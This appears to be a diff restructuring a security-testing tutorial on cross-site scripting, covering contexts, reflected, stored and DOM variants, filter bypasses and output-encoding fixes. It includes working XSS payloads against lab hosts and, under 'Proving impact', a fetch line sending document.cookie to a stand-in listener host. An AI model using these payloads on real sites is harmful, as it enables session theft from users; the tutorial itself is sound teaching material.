@@ -1,4 +1,19 @@
-## Context decides everything
+## Know — Foundations and terminology
+
+Cross-site scripting (XSS) lets attacker-controlled JavaScript run in another user's browser in the context of a trusted site. The script can read page data, act as the victim, steal tokens not protected from scripts, or modify what the user sees. XSS is not one bug but a family of context failures: the same input is harmless in one part of a page and dangerous in another.
+
+### Key terms
+
+| Term | What it means in plain English |
+| --- | --- |
+| **Reflected XSS** | The payload is included in the immediate response, usually through a URL parameter. |
+| **Stored XSS** | The payload is saved on the server and served to other users later, such as in a comment or profile. |
+| **DOM-based XSS** | Client-side JavaScript takes attacker-controlled data from a source and writes it into a dangerous sink. |
+| **Source and sink** | A source is untrusted input such as location.hash; a sink is a dangerous operation such as innerHTML. |
+| **Encoding** | Converting characters so the browser treats them as data in a specific context, such as HTML, attribute, URL or JavaScript. |
+| **Content Security Policy (CSP)** | A response header that restricts which scripts and sources a page may load. |
+
+### Context decides everything
 
 The same string is harmless in one part of a page and executable in another. XSS
 testing is the discipline of locating where your input lands and what that context
@@ -6,7 +21,7 @@ does with it.
 
 Cross-site scripting (XSS) is a vulnerability that allows attackers to inject malicious scripts into web pages viewed by other users. When a victim visits the affected page, the malicious script executes in their browser, which can lead to data theft, session hijacking, or other attacks.
 
-## Learning objectives
+### Learning objectives
 
 By the end of this tutorial you will be able to:
 
@@ -16,7 +31,7 @@ By the end of this tutorial you will be able to:
 - Apply output encoding and safe DOM APIs as the fix.
 - Understand what XSS is and how it works.
 
-## Prerequisites
+### Prerequisites
 
 - **Web basics:** Complete "Web basics for beginners" to understand HTTP, URLs and client-server communication.
 - **HTTP fundamentals:** Complete "HTTP fundamentals for testers" or "HTTP request/response analysis".
@@ -24,7 +39,23 @@ By the end of this tutorial you will be able to:
 - Burp Suite and browser DevTools.
 - Basic JavaScript.
 
-## What is cross-site scripting?
+## Understand — How it works under the hood
+
+The browser parses HTML into elements, attributes, JavaScript and URLs, and different contexts have different escape rules. In HTML text, angle brackets start tags. Inside an attribute, a quote can close the value and add an event handler. Inside a script block, the JavaScript parser applies its own rules, so HTML encoding is not enough. In a URL, javascript: can become executable. DOM XSS happens entirely in the browser: JavaScript reads a source and passes it to a sink without safe handling. Stored XSS persists because the database becomes a delivery mechanism to every later visitor.
+
+### How it works, step by step
+
+1. **Find where input appears.** Submit a unique marker and locate it in the HTML source, attributes, scripts and DOM.
+2. **Identify the context.** Decide whether you are in HTML text, an attribute, a URL, JavaScript or CSS.
+3. **Build a context-appropriate proof.** Start with a harmless marker such as a dialog or console log in a lab.
+4. **Test delivery and persistence.** Compare reflected, stored and DOM paths and check who else sees the payload.
+5. **Show impact and fix.** Demonstrate one concrete effect, then encode output and use safe DOM APIs.
+
+## Practice — Step-by-step walkthrough
+
+> Work only in an authorised lab or within a written scope. Use test accounts and test data, keep the request rate low, and stop once you have enough evidence to prove the point.
+
+### What is cross-site scripting?
 
 Cross-site scripting (XSS) is a security vulnerability that allows an attacker to inject malicious scripts into web pages that are viewed by other users. The script executes in the victim's browser under the context of the vulnerable website.
 
@@ -46,7 +77,7 @@ Cross-site scripting (XSS) is a security vulnerability that allows an attacker t
 - **Stored XSS:** The malicious script is stored on the server and served to users who view the affected page
 - **DOM-based XSS:** The vulnerability exists in client-side code rather than server-side code
 
-## Contexts and what escapes them
+### Contexts and what escapes them
 
 | Context | Example | Escape strategy |
 | --- | --- | --- |
@@ -65,7 +96,7 @@ curl -s 'https://lab.example/search?q=zqx9182' | grep -n 'zqx9182'
 
 Look at the surrounding characters. They tell you what you need to close.
 
-## Reflected XSS
+### Reflected XSS
 
 ```http
 GET /search?q=<script>alert(document.domain)</script>
@@ -84,7 +115,7 @@ block `<script>`; try alternatives that work in the same context:
 > `alert()` proves execution. `document.domain` proves which origin executed it,
 > which is what matters for impact.
 
-## Stored XSS
+### Stored XSS
 
 Feed the payload through a persistence point: profile name, comment, filename,
 support ticket, or an admin-reviewed field. Then load the page that renders it.
@@ -95,7 +126,7 @@ users. Stored XSS in a public page affects every visitor.
 Test both the direct view and any secondary rendering: exports, emails, PDFs and
 admin dashboards may render the same data with different encoding.
 
-## DOM-based XSS
+### DOM-based XSS
 
 The payload never reaches the server. Look for sources and sinks:
 
@@ -117,7 +148,7 @@ document.getElementById("greeting").innerHTML = `Hello ${name}`;
 `?name=<img src=x onerror=alert(1)>` executes without a server round trip. Burp's
 DOM Invader automates source-to-sink tracing in Chromium.
 
-## Proving impact
+### Proving impact
 
 A report needs more than an alert box. Show one of:
 
@@ -136,7 +167,7 @@ fetch("https://your-listener.example/collect?c=" + document.cookie);
 With `HttpOnly` cookies this returns nothing — which is itself useful evidence
 about impact. Prefer demonstrating an action over cookie theft.
 
-## Filters and bypasses
+### Filters and bypasses
 
 | Filter | Approach |
 | --- | --- |
@@ -149,7 +180,17 @@ about impact. Prefer demonstrating an action over cookie theft.
 A Content Security Policy that blocks inline script changes exploitability. Test
 whether the policy is enforced (check the console) rather than assuming.
 
-## The fix
+## Master — Advanced edge cases, chaining and defense
+
+Experienced testers look for DOM XSS in single-page apps where server responses look clean. They inspect source-to-sink flows, framework escape hatches such as dangerouslySetInnerHTML or bypassSecurityTrust, and postMessage handlers that do not check origin. They know CSP can block inline scripts but may be bypassed by allowed CDNs, JSONP endpoints or missing base-uri. They distinguish self-XSS from a real attack. Fixes depend on context: HTML-encode text, quote and encode attributes, use textContent instead of innerHTML, validate URL schemes and set a strict CSP with nonces or hashes.
+
+### Defense and remediation
+
+- Encode output for the exact context and use framework safe APIs instead of raw HTML insertion.
+- Use a strict Content Security Policy with nonces and avoid unsafe-inline and unsafe-eval.
+- Mark session cookies HttpOnly and validate or sanitise untrusted HTML with a maintained library.
+
+### The fix
 
 Encode on output for the destination context:
 
@@ -174,7 +215,7 @@ side, a templating engine with auto-escaping is safer than string concatenation.
 Defence in depth: `HttpOnly` cookies, a restrictive CSP, and input validation for
 shape (never as the only control).
 
-## Common mistakes
+### Common mistakes
 
 - Testing only `<script>alert(1)</script>`.
 - Reporting self-XSS (payload only the victim can type) as a vulnerability.
@@ -182,7 +223,7 @@ shape (never as the only control).
 - Forgetting stored XSS in admin-only views.
 - Missing DOM XSS because the server response is clean.
 
-## Toolbox
+### Toolbox
 
 | Purpose | Tool |
 | --- | --- |
@@ -191,7 +232,7 @@ shape (never as the only control).
 | Payload reference | PortSwigger XSS cheat sheet |
 | Lab practice | PortSwigger Academy XSS labs |
 
-## Practice lab
+### Practice lab
 
 1. Find a reflected parameter and determine its context from the raw response.
 2. Escape an attribute context with a quoted payload.
@@ -199,7 +240,7 @@ shape (never as the only control).
 4. Trace a DOM sink with DevTools and confirm execution client-side.
 5. Fix the DOM example with `textContent` and verify the payload renders as text.
 
-## Further reading
+### Further reading
 
 - OWASP — XSS Prevention Cheat Sheet.
 - PortSwigger Academy — Cross-site scripting labs.
